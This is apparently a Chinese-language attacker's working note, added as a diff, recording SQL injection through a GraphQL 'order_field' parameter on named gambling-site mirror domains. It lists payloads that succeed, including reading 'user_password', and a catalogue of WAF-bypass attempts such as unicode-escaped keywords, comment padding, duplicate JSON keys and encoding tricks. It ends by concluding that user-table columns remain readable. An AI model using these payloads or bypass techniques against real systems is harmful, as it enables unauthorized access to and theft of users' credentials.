@@ -1,0 +1,23 @@
+端点: POST https://<666镜像>/APIV2/GraphQL?l=zh-cn&pf=web&udid=x
+注入点: { User { user_bonus_system { team_bonus_system_report(input:{order_field:"<P>",current_page:1}) { page{total} team_report{user_account} } } } }
+
+可用（200）正向对照:
+  user_account / (select 1) / (select user_password)
+  zzz from zzz        -> error_code 10003（"from" 单字不拦）
+  zzz limit 1         -> 10003（"limit" 单字不拦）
+  aa\bb               -> 10003（反斜杠不拦）
+  \u002e\u002e        -> 10003（标点转义放行，GraphQL 解码为 ..）
+
+恒 403（WAF zh-Hant 页，全部实测）:
+  (select ... from ...) 任何表名          # 配对模式，与表无关
+  (select user_password \u0066rom user ...)  # 转义字母
+  (\u0073\u0065\u006c\u0065\u0063\u0074 ... \u0066\u0072\u006f\u006d ...)
+  \u0053elect / z\u0061z                    # 大写 hex、无害词一样 403 -> 规则 a
+  select/**/.../**/from / /*!50000from*/
+  \n 转义 / 真实换行 / TAB / select(1)from / 全大写 SELECT...FROM
+  4K/8K/16K/40K/100K 注释填充把 from 推远
+  重复 JSON 键 {"query":"{__typename}","query":"<恶意>"}（PHP 取最后、WAF 两键都查）
+  Content-Type: text/plain / Content-Encoding: gzip / HTTP/2
+  888.dsyule03/10/74.com、666.dsyule3627/8533/9276.com 等镜像行为一致
+
+结论: 本注入点只能读当前查询作用域（user 表）列值；跨表读=死路，除非换到不做 select…from 配对匹配的入口。
